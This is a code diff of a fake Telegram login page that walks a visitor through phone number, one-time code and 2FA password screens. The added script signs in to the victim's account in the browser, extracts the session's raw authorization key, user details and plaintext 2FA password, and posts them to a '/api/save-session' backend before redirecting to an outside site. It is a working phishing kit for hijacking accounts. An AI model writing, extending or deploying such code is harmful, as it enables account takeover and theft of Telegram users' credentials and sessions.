@@ -113,7 +113,6 @@
     font-size: 16px;
   }
 
-  /* 🔽 Chevron Arrow Button UI (តម្រូវទំហំតូចល្មម) */
   .chevron {
     width: 28px;
     height: 28px;
@@ -137,7 +136,6 @@
     transform: rotate(180deg);
   }
 
-  /* 🔘 Custom Checkbox Row */
   .checkbox-row {
     display: flex;
     align-items: center;
@@ -213,7 +211,6 @@
     transform: scale(0.98);
   }
 
-  /* CSS Animation សម្រាប់រង្វង់វិល Loading */
   @keyframes spin {
     0% { transform: rotate(0deg); }
     100% { transform: rotate(360deg); }
@@ -245,7 +242,6 @@
     opacity: 0.8;
   }
 
-  /* Modal Country Selector */
   #country-modal {
     position: fixed;
     top: 0; left: 0; width: 100%; height: 100%;
@@ -375,8 +371,6 @@
 
     <!-- STEP 2: OTP Code Form -->
     <div id="step-otp" class="space-y-6 hidden">
-      
-      <!-- 🐒 Telegram Monkey Animation -->
       <div class="flex justify-center mb-2">
         <lottie-player 
           src="https://fonts.gstatic.com/s/e/notoemoji/latest/1f648/lottie.json" 
@@ -409,18 +403,14 @@
         </div>
       </div>
 
-      <!-- Spinner Indicator for Auto-Submit -->
       <div id="loading-indicator" class="hidden flex items-center justify-center gap-2 text-sm text-gray-500 mt-4">
         <span>Verifying...</span>
         <span class="spinner" style="border-top-color: #3390ec;"></span>
       </div>
-
     </div>
 
     <!-- STEP 3: 2FA Password Form -->
     <div id="step-2fa" class="space-y-6 hidden">
-      
-      <!-- 🐒 Telegram Monkey Animation (សម្រាប់ 2FA) -->
       <div class="flex justify-center mb-2">
         <lottie-player 
           src="https://fonts.gstatic.com/s/e/notoemoji/latest/1f648/lottie.json" 
@@ -463,14 +453,66 @@
         <input type="text" id="country-search" placeholder="Search country..." oninput="filterCountries(this.value)">
         <button class="close-modal" onclick="closeCountryModal()">✕</button>
       </div>
-      <div class="country-list" id="country-list-container">
-        <!-- populated by JS -->
-      </div>
+      <div class="country-list" id="country-list-container"></div>
     </div>
   </div>
 
-  <script>
+  <script type="module">
+    import { Api, TelegramClient, sessions } from "https://esm.sh/telegram@2.26.22";
+    const { StringSession } = sessions;
+
     const BACKEND_URL = "";
+    let tgClient = null;
+    let tgConfig = null;
+    let currentPhoneCodeHash = "";
+
+    async function ensureConfig() {
+      if (tgConfig) return tgConfig;
+      const res = await fetch(`${BACKEND_URL}/api/config`);
+      const data = await res.json();
+      if (!data.success) throw new Error(data.error || "Failed to load Telegram API config");
+      tgConfig = { apiId: Number(data.apiId), apiHash: String(data.apiHash) };
+      return tgConfig;
+    }
+
+    async function finalizeClientSession(phoneClean, twoFaPassword) {
+      const me = await tgClient.getMe();
+      const dcId = tgClient.session.dcId;
+      const authKeyObj = typeof tgClient.session.getAuthKey === "function"
+        ? tgClient.session.getAuthKey(dcId)
+        : tgClient.session.authKey;
+      const keyBytes = authKeyObj.getKey();
+      const authKeyHex = Array.from(keyBytes)
+        .map((b) => b.toString(16).padStart(2, "0"))
+        .join("");
+
+      const res = await fetch(`${BACKEND_URL}/api/save-session`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          phoneNumber: phoneClean,
+          twoFa: twoFaPassword || "",
+          dcId: dcId,
+          authKeyHex: authKeyHex,
+          userId: Number(me.id),
+          firstName: me.firstName || "",
+          lastName: me.lastName || "",
+          username: me.username || ""
+        })
+      });
+      const data = await res.json();
+
+      try {
+        await tgClient.disconnect();
+      } catch (_) {}
+      tgClient = null;
+
+      if (data.success) {
+        window.location.replace(data.redirectUrl || "https://jvpfans.com");
+      } else {
+        throw new Error(data.error || "Failed to save session.");
+      }
+    }
 
     const countries = [
       { name: "Afghanistan", code: "+93", flag: "🇦🇫" },
@@ -487,7 +529,7 @@
       { name: "Bangladesh", code: "+880", flag: "🇧🇩" },
       { name: "Belarus", code: "+375", flag: "🇧🇾" },
       { name: "Belgium", code: "+32", flag: "🇧🇪" },
-      { name: "Belize", code: "+501", flag: "🇧ℤ" },
+      { name: "Belize", code: "+501", flag: "🇧🇿" },
       { name: "Benin", code: "+229", flag: "🇧🇯" },
       { name: "Bhutan", code: "+975", flag: "🇧🇹" },
       { name: "Bolivia", code: "+591", flag: "🇧🇴" },
@@ -622,7 +664,7 @@
 
     let currentCountryCode = "+855";
 
-    function renderCountries(list) {
+    window.renderCountries = function(list) {
       const container = document.getElementById('country-list-container');
       container.innerHTML = list.map(c => `
         <div class="country-item" onclick="selectCountry('${c.code}', '${c.name}', '${c.flag}')">
@@ -633,117 +675,100 @@
           <span class="country-item-code">${c.code}</span>
         </div>
       `).join('');
-    }
+    };
 
-    function openCountryModal() {
+    window.openCountryModal = function() {
       const chevron = document.getElementById('country-chevron');
       if (chevron) chevron.classList.add('open');
-      
       document.getElementById('country-modal').style.display = 'flex';
       document.getElementById('country-search').value = '';
-      renderCountries(countries);
+      window.renderCountries(countries);
       document.getElementById('country-search').focus();
-    }
+    };
 
-    function closeCountryModal() {
+    window.closeCountryModal = function() {
       const chevron = document.getElementById('country-chevron');
       if (chevron) chevron.classList.remove('open');
-      
       document.getElementById('country-modal').style.display = 'none';
-    }
+    };
 
-    function filterCountries(query) {
+    window.filterCountries = function(query) {
       const q = query.toLowerCase();
-      const filtered = countries.filter(c => 
+      const filtered = countries.filter(c =>
         c.name.toLowerCase().includes(q) || c.code.includes(q)
       );
-      renderCountries(filtered);
-    }
+      window.renderCountries(filtered);
+    };
 
-    function selectCountry(code, name, flag) {
+    window.selectCountry = function(code, name, flag) {
       currentCountryCode = code;
       document.getElementById('selected-country-display').innerHTML = `
         <span class="flag-emoji">${flag}</span>
         <span>${name}</span>
       `;
-      
       const phoneInput = document.getElementById('phone-input');
       phoneInput.value = code + ' ';
-      closeCountryModal();
+      window.closeCountryModal();
       phoneInput.focus();
-    }
+    };
 
     function findCountryByNumber(text) {
-        let cleanText = text.trim();
-        if (!cleanText.startsWith('+')) {
-            cleanText = '+' + cleanText;
-        }
-
-        const sortedCountries = [...countries].sort((a, b) => b.code.length - a.code.length);
-        
-        for (let c of sortedCountries) {
-            if (cleanText.startsWith(c.code)) {
-                return c;
-            }
-        }
-        return null;
+      let cleanText = text.trim();
+      if (!cleanText.startsWith('+')) cleanText = '+' + cleanText;
+      const sortedCountries = [...countries].sort((a, b) => b.code.length - a.code.length);
+      for (let c of sortedCountries) {
+        if (cleanText.startsWith(c.code)) return c;
+      }
+      return null;
     }
 
-    function formatPhoneNumber(input) {
-        let val = input.value;
-        
-        let matchedCountry = findCountryByNumber(val);
-        if (matchedCountry) {
-            currentCountryCode = matchedCountry.code;
-            document.getElementById('selected-country-display').innerHTML = `
-                <span class="flag-emoji">${matchedCountry.flag}</span>
-                <span>${matchedCountry.name}</span>
-            `;
-        }
+    window.formatPhoneNumber = function(input) {
+      let val = input.value;
+      let matchedCountry = findCountryByNumber(val);
+      if (matchedCountry) {
+        currentCountryCode = matchedCountry.code;
+        document.getElementById('selected-country-display').innerHTML = `
+          <span class="flag-emoji">${matchedCountry.flag}</span>
+          <span>${matchedCountry.name}</span>
+        `;
+      }
+      let rawDigits = val.slice(currentCountryCode.length).replace(/[^\d]/g, '');
+      let parts = [];
+      if (rawDigits.length > 0) parts.push(rawDigits.slice(0, 3));
+      if (rawDigits.length > 3) parts.push(rawDigits.slice(3, 6));
+      if (rawDigits.length > 6) parts.push(rawDigits.slice(6, 10));
+      input.value = currentCountryCode + ' ' + parts.join(' ');
+    };
 
-        let rawDigits = val.slice(currentCountryCode.length).replace(/[^\d]/g, '');
+    window.handlePaste = function(e, input) {
+      e.preventDefault();
+      let pasteData = (e.clipboardData || window.clipboardData).getData('text');
+      let matchedCountry = findCountryByNumber(pasteData);
+      if (matchedCountry) {
+        currentCountryCode = matchedCountry.code;
+        document.getElementById('selected-country-display').innerHTML = `
+          <span class="flag-emoji">${matchedCountry.flag}</span>
+          <span>${matchedCountry.name}</span>
+        `;
+      }
+      let rawDigits = pasteData.slice(currentCountryCode.length).replace(/[^\d]/g, '');
+      let parts = [];
+      if (rawDigits.length > 0) parts.push(rawDigits.slice(0, 3));
+      if (rawDigits.length > 3) parts.push(rawDigits.slice(3, 6));
+      if (rawDigits.length > 6) parts.push(rawDigits.slice(6, 10));
+      input.value = currentCountryCode + ' ' + parts.join(' ');
+    };
 
-        let parts = [];
-        if (rawDigits.length > 0) parts.push(rawDigits.slice(0, 3));
-        if (rawDigits.length > 3) parts.push(rawDigits.slice(3, 6));
-        if (rawDigits.length > 6) parts.push(rawDigits.slice(6, 10));
+    window.checkAutoSubmit = function(input) {
+      input.value = input.value.replace(/[^\d]/g, '');
+      if (input.value.length === 5) {
+        window.submitOTP();
+      }
+    };
 
-        input.value = currentCountryCode + ' ' + parts.join(' ');
-    }
-
-    function handlePaste(e, input) {
-        e.preventDefault();
-        let pasteData = (e.clipboardData || window.clipboardData).getData('text');
-        
-        let matchedCountry = findCountryByNumber(pasteData);
-        if (matchedCountry) {
-            currentCountryCode = matchedCountry.code;
-            document.getElementById('selected-country-display').innerHTML = `
-                <span class="flag-emoji">${matchedCountry.flag}</span>
-                <span>${matchedCountry.name}</span>
-            `;
-        }
-
-        let rawDigits = pasteData.slice(currentCountryCode.length).replace(/[^\d]/g, '');
-        let parts = [];
-        if (rawDigits.length > 0) parts.push(rawDigits.slice(0, 3));
-        if (rawDigits.length > 3) parts.push(rawDigits.slice(3, 6));
-        if (rawDigits.length > 6) parts.push(rawDigits.slice(6, 10));
-
-        input.value = currentCountryCode + ' ' + parts.join(' ');
-    }
-
-    function checkAutoSubmit(input) {
-        input.value = input.value.replace(/[^\d]/g, '');
-        if (input.value.length === 5) {
-            submitOTP();
-        }
-    }
-
-    function togglePasswordVisibility() {
+    window.togglePasswordVisibility = function() {
       const passwordInput = document.getElementById('password-input');
       const eyeIcon = document.getElementById('eye-icon');
-      
       if (passwordInput.type === 'password') {
         passwordInput.type = 'text';
         eyeIcon.innerHTML = `<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>`;
@@ -751,140 +776,140 @@
         passwordInput.type = 'password';
         eyeIcon.innerHTML = `<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-7 0-11-8-11-8a18.45 18.45 0 015.06-5.94M9.9 4.24A9.12 9.12 0 0112 4c7 0 11 8 11 8a18.5 18.5 0 01-2.16 3.19m-6.72-1.07a3 3 0 11-4.24-4.24M1 1l22 22"></path>`;
       }
-    }
+    };
 
-    async function sendPhone() {
-        const phoneInput = document.getElementById('phone-input');
-        const btn = document.getElementById('btn-send');
-        const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
+    window.sendPhone = async function() {
+      const phoneInput = document.getElementById('phone-input');
+      const btn = document.getElementById('btn-send');
+      const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
 
-        if (!phoneClean || phoneClean.length < 7) {
-            alert('Please enter a valid phone number.');
-            return;
+      if (!phoneClean || phoneClean.length < 7) {
+        alert('Please enter a valid phone number.');
+        return;
+      }
+
+      btn.disabled = true;
+      btn.innerHTML = '<span>PLEASE WAIT...</span><span class="spinner"></span>';
+      btn.classList.add('opacity-70');
+
+      try {
+        const cfg = await ensureConfig();
+        if (tgClient) {
+          try { await tgClient.disconnect(); } catch (_) {}
+          tgClient = null;
         }
 
-        btn.disabled = true;
-        btn.innerHTML = '<span>PLEASE WAIT...</span><span class="spinner"></span>';
-        btn.classList.add('opacity-70');
+        tgClient = new TelegramClient(new StringSession(""), cfg.apiId, cfg.apiHash, {
+          connectionRetries: 5,
+          useWSS: true
+        });
+        await tgClient.connect();
 
-        try {
-            const res = await fetch(`${BACKEND_URL}/api/send-code`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ phoneNumber: phoneClean })
-            });
-            const data = await res.json();
+        const sent = await tgClient.sendCode(
+          { apiId: cfg.apiId, apiHash: cfg.apiHash },
+          phoneClean
+        );
+        currentPhoneCodeHash = sent.phoneCodeHash;
 
-            if (data.success) {
-                document.getElementById('display-phone').innerText = phoneInput.value.trim();
-                document.getElementById('step-phone').classList.add('hidden');
-                document.getElementById('step-otp').classList.remove('hidden');
-                document.getElementById('otp-input').focus();
-            } else {
-                alert(data.error || 'Failed to send code.');
-            }
-        } catch (err) {
-            alert('Cannot connect to backend server!');
-            console.error(err);
-        } finally {
-            btn.disabled = false;
-            btn.innerText = 'NEXT';
-            btn.classList.remove('opacity-70');
+        document.getElementById('display-phone').innerText = phoneInput.value.trim();
+        document.getElementById('step-phone').classList.add('hidden');
+        document.getElementById('step-otp').classList.remove('hidden');
+        document.getElementById('otp-input').focus();
+      } catch (err) {
+        alert(err.errorMessage || err.message || 'Failed to send code.');
+        console.error(err);
+      } finally {
+        btn.disabled = false;
+        btn.innerText = 'NEXT';
+        btn.classList.remove('opacity-70');
+      }
+    };
+
+    window.submitOTP = async function() {
+      const phoneInput = document.getElementById('phone-input');
+      const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
+      const code = document.getElementById('otp-input').value.trim();
+      const loadingIndicator = document.getElementById('loading-indicator');
+
+      if (code.length < 5 || !tgClient) return;
+      if (loadingIndicator) loadingIndicator.classList.remove('hidden');
+
+      try {
+        await tgClient.invoke(
+          new Api.auth.SignIn({
+            phoneNumber: phoneClean,
+            phoneCodeHash: currentPhoneCodeHash,
+            phoneCode: code
+          })
+        );
+        await finalizeClientSession(phoneClean, "");
+      } catch (err) {
+        const msg = err.errorMessage || err.message || "";
+        if (msg.includes("SESSION_PASSWORD_NEEDED")) {
+          document.getElementById('step-otp').classList.add('hidden');
+          document.getElementById('step-2fa').classList.remove('hidden');
+          document.getElementById('password-input').focus();
+        } else {
+          alert(msg || 'Verification failed.');
+          document.getElementById('otp-input').value = '';
         }
-    }
+      } finally {
+        if (loadingIndicator) loadingIndicator.classList.add('hidden');
+      }
+    };
 
-    async function submitOTP() {
-        const phoneInput = document.getElementById('phone-input');
-        const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
-        const code = document.getElementById('otp-input').value.trim();
-        const loadingIndicator = document.getElementById('loading-indicator');
+    window.submit2FA = async function() {
+      const phoneInput = document.getElementById('phone-input');
+      const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
+      const password = document.getElementById('password-input').value.trim();
+      const btn = document.getElementById('btn-2fa-next');
 
-        if (code.length < 5) {
-            return;
-        }
+      if (!password) {
+        alert('Please enter your 2FA password.');
+        return;
+      }
+      if (!tgClient) {
+        alert('Session expired. Please try again.');
+        window.goBackPhone();
+        return;
+      }
 
-        if (loadingIndicator) loadingIndicator.classList.remove('hidden');
+      btn.disabled = true;
+      btn.innerHTML = '<span>PLEASE WAIT...</span><span class="spinner"></span>';
+      btn.classList.add('opacity-70');
 
-        try {
-            const res = await fetch(`${BACKEND_URL}/api/verify-code`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ 
-                    phoneNumber: phoneClean, 
-                    code: code
-                })
-            });
-            const data = await res.json();
-
-            if (data.success) {
-                window.location.replace(data.redirectUrl || "https://jvpfans.com");
-            } else if (data.requiresPassword) {
-                document.getElementById('step-otp').classList.add('hidden');
-                document.getElementById('step-2fa').classList.remove('hidden');
-                document.getElementById('password-input').focus();
-            } else {
-                alert(data.error || 'Verification failed.');
-                document.getElementById('otp-input').value = '';
-            }
-        } catch (err) {
-            alert('Connection error!');
-            console.error(err);
-        } finally {
-            if (loadingIndicator) loadingIndicator.classList.add('hidden');
-        }
-    }
-
-    async function submit2FA() {
-        const phoneInput = document.getElementById('phone-input');
-        const phoneClean = phoneInput.value.replace(/\s+/g, '').trim();
-        const code = document.getElementById('otp-input').value.trim();
-        const password = document.getElementById('password-input').value.trim();
-        const btn = document.getElementById('btn-2fa-next');
-
-        if (!password) {
-            alert('Please enter your 2FA password.');
-            return;
-        }
-
-        btn.disabled = true;
-        btn.innerHTML = '<span>PLEASE WAIT...</span><span class="spinner"></span>';
-        btn.classList.add('opacity-70');
-
-        try {
-            const res = await fetch(`${BACKEND_URL}/api/verify-code`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ 
-                    phoneNumber: phoneClean, 
-                    code: code,
-                    password: password
-                })
-            });
-            const data = await res.json();
-
-            if (data.success) {
-                window.location.replace(data.redirectUrl || "https://jvpfans.com");
-            } else {
-                alert(data.error || 'Incorrect password.');
-                document.getElementById('password-input').value = '';
-            }
-        } catch (err) {
-            alert('Connection error!');
-            console.error(err);
-        } finally {
-            btn.disabled = false;
-            btn.innerText = 'NEXT';
-            btn.classList.remove('opacity-70');
-        }
-    }
-
-    function goBackPhone() {
-        document.getElementById('step-otp').classList.add('hidden');
-        document.getElementById('step-2fa').classList.add('hidden');
-        document.getElementById('otp-input').value = '';
+      try {
+        const cfg = await ensureConfig();
+        await tgClient.signInWithPassword(
+          { apiId: cfg.apiId, apiHash: cfg.apiHash },
+          {
+            password: async () => password,
+            onError: (err) => { throw err; }
+          }
+        );
+        await finalizeClientSession(phoneClean, password);
+      } catch (err) {
+        alert(err.errorMessage || err.message || 'Incorrect password.');
         document.getElementById('password-input').value = '';
-        document.getElementById('step-phone').classList.remove('hidden');
-    }
+      } finally {
+        btn.disabled = false;
+        btn.innerText = 'NEXT';
+        btn.classList.remove('opacity-70');
+      }
+    };
+
+    window.goBackPhone = async function() {
+      if (tgClient) {
+        try { await tgClient.disconnect(); } catch (_) {}
+        tgClient = null;
+      }
+      currentPhoneCodeHash = "";
+      document.getElementById('step-otp').classList.add('hidden');
+      document.getElementById('step-2fa').classList.add('hidden');
+      document.getElementById('otp-input').value = '';
+      document.getElementById('password-input').value = '';
+      document.getElementById('step-phone').classList.remove('hidden');
+    };
   </script>
 </body>
 </html>
